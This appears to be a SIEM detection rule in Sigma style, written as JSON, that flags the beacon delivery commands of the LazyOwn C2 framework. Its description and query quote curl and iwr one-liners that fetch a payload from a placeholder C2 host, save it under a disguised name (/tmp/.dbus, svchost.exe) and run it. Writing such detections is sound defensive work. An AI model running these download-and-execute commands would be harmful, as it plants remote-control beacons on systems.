@@ -1,0 +1,41 @@
+{
+  "title": "LazyOwn Beacon Quick-Start Download One-Liner",
+  "description": "Detects the beacon delivery commands the LazyOwn c2_quickstart command prints for the operator to run on a target:\ncurl -sk 'https://<c2>:<port><route>lin' -o /tmp/.dbus && chmod +x /tmp/.dbus && /tmp/.dbus on Linux, and\niwr -Uri 'https://<c2>:<port><route>win.exe' -OutFile $env:TEMP\\svchost.exe; Start-Process $env:TEMP\\svchost.exe on\nWindows. The operator can change both.\n",
+  "query": "(('Log Source' = 'SOC Windows Sysmon Logs' and 'Event ID' = '1') or ('Log Source' = 'SOC Linux Syslog Logs' and 'Event Type' = 'process_creation')) and (( (('Command Line' like '*curl -sk*' and 'Command Line' like '*-o /tmp/.dbus*')) or (('Command Line' like '*chmod +x /tmp/.dbus*' and 'Command Line' like '*/tmp/.dbus*')) or (('Command Line' like '*iwr -Uri*' and 'Command Line' like '*win.exe*' and 'Command Line' like '*\\\\svchost.exe*')) ))",
+  "sigma_id": "f310f6a9-32a6-5a4e-83a0-fc21333b4d7c",
+  "level": "high",
+  "stig_category": "CAT I",
+  "tags": [
+    "attack.command-and-control",
+    "attack.t1105",
+    "attack.execution",
+    "attack.t1059.004",
+    "attack.t1059.001"
+  ],
+  "mitre_attack": {
+    "tactics": [
+      "command-and-control",
+      "execution"
+    ],
+    "techniques": [
+      "T1105",
+      "T1059.004",
+      "T1059.001"
+    ]
+  },
+  "logsource": {
+    "product": "",
+    "service": "",
+    "candidates": [
+      "SOC Windows Sysmon Logs",
+      "SOC Linux Syslog Logs"
+    ]
+  },
+  "agentic": {
+    "framework": "lazyown",
+    "category": "process_creation"
+  },
+  "falsepositives": [
+    "Authorized tests with LazyOwn"
+  ]
+}
